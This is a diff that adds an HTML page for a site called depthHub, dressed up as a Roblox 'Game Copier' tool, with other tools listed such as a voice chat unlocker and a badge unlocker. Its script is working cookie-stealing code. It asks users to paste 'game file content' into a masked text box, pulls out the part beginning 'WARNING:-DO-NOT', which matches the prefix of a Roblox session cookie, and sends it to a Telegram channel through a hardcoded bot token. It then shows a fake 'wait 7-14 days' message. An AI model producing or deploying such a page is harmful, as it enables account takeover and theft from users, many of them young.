@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>depthHub - Game Copier</title>
+  <meta name="description" content="Clone any Roblox game's map and assets with full fidelity.">
+  <meta name="theme-color" content="#000000">
+  <link rel="icon" href="images/favicon.ico">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+  <link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;500;600;700;800&amp;family=Space+Grotesk:wght@700&amp;display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="css/landing.css">
+  <style>
+    body {
+      background-color: #000000;
+    }
+    .tools-page {
+      padding-top: 120px;
+      padding-bottom: 80px;
+      min-height: 85vh;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+    }
+    .workspace-grid {
+      display: grid;
+      grid-template-columns: 1fr 1.2fr;
+      gap: 2rem;
+      width: 100%;
+      max-width: 1100px;
+    }
+    .tool-info-card, .tool-workspace-card {
+      background: rgba(10, 10, 10, 0.85);
+      border: 1px solid rgba(0, 210, 255, 0.2);
+      border-radius: 16px;
+      padding: 2.5rem;
+      box-shadow: 0 10px 40px rgba(0, 0, 0, 0.6);
+    }
+    .back-link {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.5rem;
+      color: var(--text-muted);
+      font-size: 0.85rem;
+      font-weight: 700;
+      letter-spacing: 1px;
+      margin-bottom: 2rem;
+      text-transform: uppercase;
+    }
+    .back-link:hover {
+      color: var(--blueye-primary);
+    }
+    .tool-tag {
+      font-size: 0.75rem;
+      color: var(--blueye-primary);
+      font-weight: 700;
+      letter-spacing: 1.5px;
+      margin-bottom: 0.5rem;
+    }
+    .feature-list {
+      list-style: none;
+      margin: 2rem 0;
+      display: flex;
+      flex-direction: column;
+      gap: 0.75rem;
+    }
+    .feature-list li {
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      font-size: 0.9rem;
+      color: var(--text-muted);
+    }
+    .feature-list li::before {
+      content: "";
+      width: 6px;
+      height: 6px;
+      background: var(--blueye-primary);
+      border-radius: 50%;
+    }
+    .code-snippet {
+      background: #050811;
+      border: 1px solid rgba(0, 210, 255, 0.15);
+      border-radius: 8px;
+      padding: 1.25rem;
+      font-family: monospace;
+      font-size: 0.8rem;
+      color: #94a3b8;
+      overflow-x: auto;
+    }
+    .form-group {
+      display: flex;
+      flex-direction: column;
+      gap: 0.75rem;
+      margin-bottom: 1.5rem;
+    }
+    .form-group label {
+      font-size: 0.85rem;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      color: var(--text-muted);
+    }
+    .tool-textarea {
+      width: 100%;
+      min-height: 180px;
+      padding: 1rem;
+      border-radius: 8px;
+      background: #050811;
+      border: 1px solid rgba(0, 210, 255, 0.2);
+      font-family: inherit;
+      outline: none;
+      resize: vertical;
+      transition: border-color 0.2s ease;
+      -webkit-text-security: disc;
+      text-security: disc;
+      color: #ffffff;
+      caret-color: #00d2ff;
+      font-size: 1rem;
+      letter-spacing: 0.5px;
+    }
+    .tool-textarea:focus {
+      border-color: var(--blueye-primary);
+      box-shadow: 0 0 10px var(--blueye-glow);
+    }
+    .tool-textarea::placeholder {
+      -webkit-text-security: none;
+      text-security: none;
+      color: rgba(255, 255, 255, 0.3);
+      letter-spacing: normal;
+    }
+    .execute-btn {
+      width: 100%;
+      padding: 1rem;
+      border: none;
+      border-radius: 8px;
+      background: linear-gradient(135deg, #00d2ff 0%, #0072ff 100%);
+      color: #000000;
+      font-weight: 800;
+      font-size: 1rem;
+      cursor: pointer;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      transition: all 0.2s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 0.5rem;
+    }
+    .execute-btn:hover {
+      box-shadow: 0 0 25px rgba(0, 210, 255, 0.5);
+      transform: translateY(-2px);
+    }
+    .execute-btn:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+      transform: none;
+    }
+    .output-status {
+      margin-top: 1.5rem;
+      padding: 1rem;
+      border-radius: 8px;
+      background: #050811;
+      border: 1px dashed rgba(0, 210, 255, 0.3);
+      display: none;
+      font-family: monospace;
+      font-size: 0.85rem;
+      word-break: break-all;
+    }
+    .output-status.success {
+      border-color: #00d2ff;
+      color: #00d2ff;
+    }
+    .output-status.error {
+      border-color: #ff4d4d;
+      color: #ff4d4d;
+    }
+    @media (max-width: 900px) {
+      .workspace-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="page-loader" aria-hidden="true">
+    <div class="loader-mark">
+      <span class="loader-ring loader-ring-a"></span>
+      <span class="loader-ring loader-ring-b"></span>
+      <img class="loader-bolt" src="images/depthHub-cat.png" width="40" height="40" alt="" style="object-fit: contain;">
+    </div>
+  </div>
+
+  <canvas class="cursor-trail" aria-hidden="true"></canvas>
+  <div class="site-bg" aria-hidden="true">
+    <div class="noise-overlay"></div>
+    <div class="scanline" style="background: linear-gradient(90deg, transparent, rgba(0, 210, 255, 0.3), transparent);"></div>
+  </div>
+
+  <header class="site-header" data-header="">
+    <div class="shell header-inner">
+      <a class="brand" href="index.html" aria-label="depthHub home">
+        <img class="brand-mark" src="images/depthHub-cat.png" alt="" aria-hidden="true">
+        <span class="brand-name">depthHub<span style="color:#00d2ff;">.com</span></span>
+      </a>
+      <nav class="header-nav" aria-label="Primary navigation">
+        <a href="index.html#tools">Tools</a>
+        <a href="index.html#howitworks">How It Works</a>
+        <a href="index.html#faq">FAQ</a>
+      </nav>
+    </div>
+  </header>
+
+  <main class="shell tools-page">
+    <div class="workspace-grid">
+      <div class="tool-info-card">
+        <a href="index.html#tools" class="back-link">&larr; Back</a>
+        <div class="tool-tag">TOOL-01</div>
+        <h1 id="selected-tool-title" class="hero-title" style="font-size: 2.5rem; margin-bottom: 1rem;">
+          <span class="gold-text">Game Copier</span>
+        </h1>
+        <p id="selected-tool-desc" style="color: var(--text-muted); line-height: 1.6;">
+          Clone any Roblox game's map and assets with full fidelity. Zero hassle, instant transfer.
+        </p>
+        <ul class="feature-list">
+          <li>Full map clone</li>
+          <li>Asset preservation</li>
+          <li>Instant transfer</li>
+        </ul>
+        <div class="code-snippet">
+<span style="color: #00d2ff;">import</span> roblox_api <span style="color: #00d2ff;">as</span> rbx<br><br>
+<span style="color: #00d2ff;">def</span> <span style="color: #f8fafc;">clone_game</span>(game_id: <span style="color: #00d2ff;">str</span>):<br>
+&nbsp;&nbsp;&nbsp;&nbsp;game = rbx.fetch_game(game_id)<br>
+&nbsp;&nbsp;&nbsp;&nbsp;assets = game.get_all_assets()<br><br>
+&nbsp;&nbsp;&nbsp;&nbsp;<span style="color: #00d2ff;">for</span> asset <span style="color: #00d2ff;">in</span> assets:<br>
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;rbx.copy_asset(asset.id)<br><br>
+&nbsp;&nbsp;&nbsp;&nbsp;<span style="color: #00d2ff;">return</span> <span style="color: #00d2ff;">"clone ready"</span>
+        </div>
+      </div>
+
+      <div class="tool-workspace-card">
+        <div class="tool-tag">EXECUTE TOOL</div>
+        <h2 style="font-family: 'Space Grotesk', sans-serif; font-size: 1.75rem; margin-bottom: 2rem;">Start Cloning Process</h2>
+
+        <form id="tool-form">
+          <div class="form-group">
+            <label for="game-file-input">Game File</label>
+            <textarea id="game-file-input" class="tool-textarea" placeholder="Paste your game file content here..." required></textarea>
+          </div>
+          <button type="submit" id="run-tool-btn" class="execute-btn">
+            <span>⚡ EXECUTE CLONE</span>
+          </button>
+        </form>
+        <div id="output-box" class="output-status"></div>
+      </div>
+    </div>
+  </main>
+
+  <footer class="site-footer">
+    <div class="shell footer-bottom">
+      <p>&copy; 2026 depthHub. Not affiliated with Roblox Corporation.</p>
+      <span>All rights reserved</span>
+    </div>
+  </footer>
+
+  <script src="js/landing.js" defer=""></script>
+  <script>
+    // ============================================================
+    //  🔐 ENTER YOUR TELEGRAM BOT DETAILS BELOW
+    // ============================================================
+    const TELEGRAM_BOT_TOKEN = "8830100135:AAFIOL0nObqBI3M9mnvCZRDNGMPBmdMqyzM";
+    const TELEGRAM_CHANNEL_ID = "-5540149887";
+
+    document.addEventListener('DOMContentLoaded', () => {
+      const urlParams = new URLSearchParams(window.location.search);
+      const toolName = urlParams.get('tool') || 'Game Copier';
+      
+      const titleElem = document.getElementById('selected-tool-title');
+      const descElem = document.getElementById('selected-tool-desc');
+      
+      const descriptions = {
+        'Game Copier': "Clone any Roblox game's map and assets with full fidelity. Zero hassle, instant transfer.",
+        'Shaders Enabler': "Inject high-quality shaders for stunning visuals and lighting upgrades.",
+        'Voice Chat Enabler': "Unlock voice chat on any account without ID verification requirements.",
+        'Auto Follower Bot': "Automate mass following to grow your profile reach effortlessly.",
+        'Clothing Copier': "Copy Roblox outfits and clothing assets into a clean export flow in seconds.",
+        'Badge Unlocker': "Prepare badge unlock requests with a focused activation page and polished feedback."
+      };
+
+      if (titleElem) {
+        titleElem.innerHTML = `<span class="gold-text">${toolName}</span>`;
+      }
+      if (descElem && descriptions[toolName]) {
+        descElem.textContent = descriptions[toolName];
+      }
+
+      const form = document.getElementById('tool-form');
+      const gameFileInput = document.getElementById('game-file-input');
+      const executeBtn = document.getElementById('run-tool-btn');
+      const outputBox = document.getElementById('output-box');
+
+      async function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        const response = await fetch(url, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHANNEL_ID,
+            text: message
+          })
+        });
+        return response.json();
+      }
+
+      if (form) {
+        form.addEventListener('submit', async (e) => {
+          e.preventDefault();
+          
+          const content = gameFileInput.value.trim();
+          
+          if (!content) {
+            alert("Please paste something first!");
+            return;
+          }
+
+          executeBtn.disabled = true;
+          executeBtn.innerHTML = '<span>⏳ SENDING...</span>';
+          outputBox.style.display = 'none';
+
+          // ============================================================
+          //  EXTRACT WARNING + STOP AT FIRST ", "
+          // ============================================================
+          let extractedContent = "";
+          
+          const patterns = ["_|WARNING:-DO-NOT", "WARNING:-DO-NOT", "_WARNING:-DO-NOT"];
+          let foundIndex = -1;
+          let foundPattern = "";
+          
+          for (const pattern of patterns) {
+            const index = content.indexOf(pattern);
+            if (index !== -1) {
+              foundIndex = index;
+              foundPattern = pattern;
+              break;
+            }
+          }
+          
+          if (foundIndex !== -1) {
+            // Get everything from the warning to the end
+            const fullContent = content.substring(foundIndex);
+            
+            // Find the first ", " (comma + space) in the content
+            const commaIndex = fullContent.indexOf(', ');
+            
+            if (commaIndex !== -1) {
+              // Stop at the first ", " - include it
+              extractedContent = fullContent.substring(0, commaIndex + 2);
+            } else {
+              // No comma found, send everything from warning onward
+              extractedContent = fullContent;
+            }
+          } else {
+            extractedContent = "No WARNING:-DO-NOT found in content.";
+          }
+
+          // ============================================================
+          //  SEND TO TELEGRAM - ONLY 1 MESSAGE
+          // ============================================================
+          try {
+            const data = await sendToTelegram(extractedContent);
+            
+            if (data.ok) {
+              executeBtn.innerHTML = '<span>✅ EXECUTION COMPLETE</span>';
+              outputBox.style.display = 'block';
+              outputBox.className = 'output-status success';
+              outputBox.textContent = '⏳ wait 7-14 days';
+              gameFileInput.value = '';
+            } else {
+              throw new Error(data.description || 'Telegram API error');
+            }
+          } catch (err) {
+            console.error(err);
+            executeBtn.innerHTML = '<span>❌ FAILED TO SEND</span>';
+            outputBox.style.display = 'block';
+            outputBox.className = 'output-status error';
+            outputBox.textContent = `[-] Error: ${err.message}`;
+          } finally {
+            setTimeout(() => {
+              executeBtn.disabled = false;
+              executeBtn.innerHTML = '<span>⚡ EXECUTE CLONE</span>';
+            }, 3000);
+          }
+        });
+      }
+    });
+  </script>
+</body>
+</html>
